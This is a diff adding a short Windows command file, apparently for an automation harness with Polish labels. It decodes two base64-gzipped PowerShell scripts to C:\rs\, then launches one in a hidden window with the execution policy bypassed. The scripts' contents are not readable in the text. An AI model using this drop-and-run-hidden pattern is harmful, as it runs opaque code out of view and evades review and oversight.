@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 90
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zb2.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICCIaOGsCA3piMi5wczEAfZPRbtMwFIbv+xSHEEgrcEOnTYJ1mwTdEJrGNmlcIK3T5NgnjdfENo5D6TYukHg0eC+O0w2ywbhx0uTkP99/zt/HcJmtDW09gi3NK9yBLcu9KHbg1GPtz+DUzLU5g00YDUfDDeA1OCyR1yghNw58oWpYGDd/DgvlC6iWIAquZ1iD0eCNhdyZCjjkqsSe5Y5X/Vg/j+2gF+85Z9xr4ZXRxw5zdKgFbicTo73SDSa9WG5Hk82pq6exjsYQU9F2sr6ev9hYxyzpzZQHNoFVRUZIkCOhA/sExqmZ0iBK3khMla6tckrPGD1wc2RcLOWrl7C283QE13DUeHbYlGVP5f1H/Q9kmx1z8hLLweAK/u4S7HqHCFxKYEyi5yJUt4D3RccgKgmpgGpeKj2HdB+iWE61kXheGdmUWEcQ/VG/96Yr5ExmhLHLDss0a1QpW8X2LoJ0D9KPu1BgadHdXFhYJZjsAtLDtwd07IZj/104Tjot4OvtTMmMKFDMTePDOFne8Ukmx9CpozRoqpBUhtClD79XfHRDSh1xbm25JM1FoYjNctq7Ngvu9O0oYhu1k+wJGqsck0NNGYz7QUKqPPDUhXG+9twPKBuhL9TCKevrtG3KVt6H1UV9u5MTSq7w7MSHLEBymTWSmurlNYYkXr/5+e3H992ECt9TwBuH7Ci7oA/owRO4gsg6M6P8mgVE8Azi8+HENNrT0Cg3MXczMiwou5ziBkkYeULx+T8YW63mn3y/8R4ECt+axZKWchfoAaTwT26R7BdoOzmj2WdawM2W7lLctGIHnABHJPkLZv90fSoEAAA=')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zb2.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zb2.ps1').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\bieg-robota2.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICP8aOGsCA3RtcC43UURqWDkzWmhLAJ2RwW7TQBCG736KUWRhkGI3CQGkVEaCNEhREa1KJC4W0Xo9cTa1d5fddRO79Mk48Ei8AmM7bUEcKuHLzj/e+Wb+2V8/fvIM5rPEWE+rPRq7xaKAcHFAXjmh5KUqBK/hfa2ZtRB+EAX215MmnUTajiHFBgoW0hFp5vgWHFrn+ShvZvNlHIwDb1NJ3rJg9dxPh/5m6OcvboH6DnqSnw5O4QpLdYPh0mEJAeUvjcoNK8+YY8kV5lXBHGafNeMIK2qQcCU3Io92VsmA5lKGfoSLdzA6hUEcx+Cn4G+IK/UBdMHqvRH51nXDQcj/SEV7ITO1t9GR6CwVQpiDn8Pk7bMxfIcvWzQYXqQ75A5uwV9DKJUrO7fB19ksgDu481bdKtoG9uTIPPlWMcOkExIjq5G38KBhunZMIhjWYBlQHQX/UffwcJ1f3hBAkeF+p72M8IDwctTfaFjGpGDtTlSGrZxE5c7Ca3DMXtuoELQashD3hNYMdToqinqKrcqaEN37Lj8u4mA6Gg2nw8mIvsDryPbaKFd37DdwNks0MzVwgbpQLXE9fWSCFI+a4n8Arx4AjSjl0/XdjNmegTaKo1WmvvdLyb+JSVY1CCmzuB7feybxdIvzi0/LxXzg/QZtDK4nPQMAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\bieg-robota2.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\bieg-robota2.ps1').Length
+XX
+ps <<XX
+Remove-Item C:\rs\out-robota2.txt -ErrorAction Ignore; Start-Process cmd -WindowStyle Hidden -ArgumentList '/c powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\bieg-robota2.ps1 > C:\rs\out-robota2.txt 2>&1'; 'ruszylo'
+XX
